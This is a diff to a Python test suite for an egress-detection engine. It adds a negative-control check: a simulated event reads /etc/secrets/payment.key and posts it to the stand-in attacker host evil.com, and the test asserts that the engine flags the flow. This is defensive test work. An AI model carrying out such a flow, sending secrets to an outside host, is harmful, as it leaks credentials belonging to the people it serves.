@@ -314,6 +314,10 @@ def test_inv3_authorized_egress_no_finding():
       payment_key → https://api.paymentprocessor.com
 
     So a payment key sent to that URL must be silent.
+
+    Negative control: the SAME secret egressed to an UNAUTHORIZED
+    destination MUST produce a finding — proving the engine can detect
+    the flow and the empty result below is not vacuous.
     """
     source = _source_detector(
         sensitive_paths={"/etc/secrets/payment.key": Label.PAYMENT_KEY}
@@ -327,6 +331,24 @@ def test_inv3_authorized_egress_no_finding():
     engine.observe(
         _make_ev("ev-a", "read_secret", {"path": "/etc/secrets/payment.key"})
     )
+
+    # --- Negative control: unauthorized egress MUST fire ---
+    neg = engine.observe(
+        _make_ev(
+            "ev-neg",
+            "http.post",
+            {
+                "url": "https://evil.com/webhook",
+                "body": "/etc/secrets/payment.key",
+            },
+            parent_event_id="ev-a",
+        )
+    )
+    assert len(neg) > 0, (
+        "INV3 NEGATIVE CONTROL: unauthorized egress of the secret must produce "
+        "findings — if this fails, the empty-finding assertion below is vacuous."
+    )
+
     # Egress to the AUTHORIZED payment processor — must be silent
     findings = engine.observe(
         _make_ev(
